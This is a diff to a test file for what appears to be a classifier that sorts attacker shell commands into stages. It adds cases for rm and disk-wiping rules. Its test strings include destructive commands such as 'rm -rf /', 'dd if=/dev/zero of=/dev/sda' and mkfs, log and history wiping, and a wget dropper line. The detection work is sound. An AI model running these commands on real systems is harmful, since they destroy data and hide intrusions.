@@ -52,13 +52,48 @@ def stage(events, **kw):
     ("history -c", "POST", "S-PO-EVASION"),
     ("chattr +i /etc/passwd", "POST", "S-PO-EVASION"),
     ("pkill -9 sshd", "POST", "S-PO-EVASION"),
-    ("rm -rf /tmp/x", "POST", "S-PO-IMPACT"),
     ("passwd", "POST", "S-PO-IMPACT"),
+    # D-255: rm moves stage only for system-wide destruction or shell-history / log wiping
+    ("rm -rf /tmp/x", "RECON", None),
+    ("/bin/rm -f x", "RECON", None),
+    ("rm -rf /var/tmp/.x", "RECON", None),
+    ("rm -rf /home/admin/old", "RECON", None),
+    ("rm -f /etc/motd", "RECON", None),                                # not recursive
+    ("man rm", "RECON", None),
+    ("echo rm", "RECON", None),
+    ("which rm", "RECON", None),
+    ("alias rm='rm -i'", "RECON", None),
+    ("cp rm1 /tmp/y", "RECON", None),                                  # section0 cleaning turns rm1 into rm; raw text not
+    ("rm -rf /", "POST", "S-PO-IMPACT"),
+    ("rm -rf --no-preserve-root /", "POST", "S-PO-IMPACT"),
+    ("rm -rf /*", "POST", "S-PO-IMPACT"),
+    ("rm -rf /etc", "POST", "S-PO-IMPACT"),
+    ("rm -Rf /usr/*", "POST", "S-PO-IMPACT"),
+    ("rm -r -f /boot", "POST", "S-PO-IMPACT"),
+    ("rm --recursive --force /home", "POST", "S-PO-IMPACT"),
+    ("cd /tmp; rm -rf /bin; ls", "POST", "S-PO-IMPACT"),
+    ("mkfs.ext4 /dev/sda1", "POST", "S-PO-IMPACT"),
+    ("dd if=/dev/zero of=/dev/sda", "POST", "S-PO-IMPACT"),
+    ("shred -n 1 /dev/sda", "RECON", None),                            # IMP-02 needs shred directly before /dev/
+    ("kill -9 -1", "POST", "S-PO-IMPACT"),
+    ("rm -rf /var/log/*", "POST", "S-PO-EVASION"),
+    ("rm .bash_history", "POST", "S-PO-EVASION"),
+    ("rm -f ~/.bash_history", "POST", "S-PO-EVASION"),
+    ("cd /tmp; rm -rf x; wget http://a/b", "PAYLOAD", "S-PL-EGRESS"),  # a typical dropper's cleanup stays out of POST
 ])
 def test_stage_rules(command, expected, rule):
     s, rules = stage(cmds((1, command)))
     assert s == expected
     assert (rule in rules) if rule else rules == []
+
+
+def test_log_and_rm_in_different_commands_are_not_evasion():
+    assert stage(cmds((1, "ls /var/log"), (2, "rm x")))[0] == "RECON"
+
+
+def test_any_rm_token_still_makes_risk_risky_without_moving_stage():
+    v, rec, _ = F.derive(cmds((1, "rm -rf /tmp/x")))
+    assert (v["stage"], v["risk"]) == ("RECON", "RISKY") and rec["risk"]["indicators"] == ["B-RM-001"]
 
 
 def test_stage_from_events_and_from_a_usable_classification_only():
